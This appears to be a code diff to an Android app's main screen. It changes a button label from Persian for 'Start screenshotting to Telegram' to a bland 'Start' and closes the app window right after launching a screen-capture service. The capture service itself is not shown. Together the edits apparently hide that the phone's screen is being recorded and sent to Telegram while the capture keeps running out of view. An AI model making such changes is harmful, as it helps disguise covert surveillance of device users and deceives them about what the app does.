@@ -20,7 +20,8 @@ class MainActivity : AppCompatActivity() {
         layout.gravity = android.view.Gravity.CENTER
         
         val btn = Button(this)
-        btn.text = "شروع اسکرین‌شات به تلگرام"
+        // تغییر متن دکمه به "شروع کنید"
+        btn.text = "شروع کنید"
         
         btn.setOnClickListener {
             val mgr = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
@@ -38,6 +39,9 @@ class MainActivity : AppCompatActivity() {
             intent.putExtra("resultCode", resultCode)
             intent.putExtra("data", data)
             startForegroundService(intent)
+            
+            // بستن صفحه اپلیکیشن بلافاصله بعد از شروع سرویس
+            finish() 
         }
     }
 }
